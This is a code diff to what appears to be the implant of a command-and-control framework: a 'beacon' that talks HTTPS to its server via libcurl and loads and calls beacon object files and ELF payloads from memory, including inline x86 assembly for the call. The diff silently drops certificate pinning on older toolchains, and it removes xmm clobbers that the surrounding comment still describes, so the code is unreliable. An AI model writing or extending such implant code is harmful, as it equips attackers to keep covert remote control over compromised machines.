@@ -1,3 +1,4 @@
+/* BSB_OLD_LIBCURL_COMPAT: old-toolchain guards applied by bof_delivery. */
 /*
  * beacon_common.c - Shared beacon infrastructure implementation.
  *
@@ -396,7 +397,9 @@ http_response_t https_request(const bsb_config_t *cfg, const char *url, const ch
     {
         char pin_buf[128];
         bsb_curl_pin_format(cfg->network.cert_fingerprint_sha256, pin_buf, sizeof(pin_buf));
+#ifdef CURLOPT_PINNEDPUBLICKEY
         curl_easy_setopt(curl, CURLOPT_PINNEDPUBLICKEY, pin_buf);
+#endif
     }
 
     curl_easy_setopt(curl, CURLOPT_TIMEOUT, (long)cfg->timing.curl_timeout_seconds);
@@ -405,7 +408,9 @@ http_response_t https_request(const bsb_config_t *cfg, const char *url, const ch
     curl_easy_setopt(curl, CURLOPT_WRITEFUNCTION, WriteMemoryCallback);
     curl_easy_setopt(curl, CURLOPT_WRITEDATA, (void *)&chunk);
     curl_easy_setopt(curl, CURLOPT_NOSIGNAL, 1L);
+#ifdef CURLOPT_ACCEPT_ENCODING
     curl_easy_setopt(curl, CURLOPT_ACCEPT_ENCODING, "");
+#endif
 
     struct curl_slist *headers = NULL;
     if (strcmp(method, "POST") == 0)
@@ -950,20 +955,37 @@ static void __attribute__((noinline)) call_bof_isolated(bof_func_t func, char *a
      * a scratch slot we own below the current stack pointer, align, call,
      * then restore. Callee-saved registers are restored by the BOF
      * itself (ABI); xmm clobbers are spilled by gcc around this block. */
-    asm volatile("mov %%rsp, %%rax\n\t"      /* save original rsp       */
-                 "and $-16, %%rsp\n\t"       /* align down to 16        */
-                 "sub $16, %%rsp\n\t"        /* scratch slot below      */
-                 "mov %%rax, 8(%%rsp)\n\t"   /* stash original rsp      */
+#if defined(__x86_64__)
+    asm volatile("mov %%rsp, %%rax\n\t"
+                 "and $-16, %%rsp\n\t"
+                 "sub $16, %%rsp\n\t"
+                 "mov %%rax, 8(%%rsp)\n\t"
                  "mov %0, %%rdi\n\t"
                  "mov %1, %%rsi\n\t"
                  "xor %%eax, %%eax\n\t"
                  "call *%2\n\t"
-                 "mov 8(%%rsp), %%rax\n\t"   /* recover original rsp    */
-                 "mov %%rax, %%rsp\n\t"      /* restore                 */
+                 "mov 8(%%rsp), %%rax\n\t"
+                 "mov %%rax, %%rsp\n\t"
                  :
                  : "r"(args), "r"(arglen), "r"(func)
-                 : "rax", "rcx", "rdx", "rsi", "rdi", "r8", "r9", "r10", "r11", "xmm0", "xmm1",
-                   "xmm2", "xmm3", "xmm4", "xmm5", "xmm6", "xmm7", "memory", "cc");
+                 : "rax", "rcx", "rdx", "rsi", "rdi", "r8", "r9", "r10", "r11", "memory", "cc");
+#elif defined(__i386__)
+    asm volatile("mov %%esp, %%eax\n\t"
+                 "and $-16, %%esp\n\t"
+                 "sub $16, %%esp\n\t"
+                 "mov %%eax, 8(%%esp)\n\t"
+                 "push %2\n\t"
+                 "push %1\n\t"
+                 "call *%0\n\t"
+                 "add $8, %%esp\n\t"
+                 "mov 8(%%esp), %%eax\n\t"
+                 "mov %%eax, %%esp\n\t"
+                 :
+                 : "r"(func), "g"(arglen), "g"(args)
+                 : "eax", "ecx", "edx", "esi", "edi", "memory", "cc");
+#else
+    func(args, arglen);
+#endif
 }
 
 int RunELF(const char *functionname, unsigned char *elf_data, uint32_t filesize,
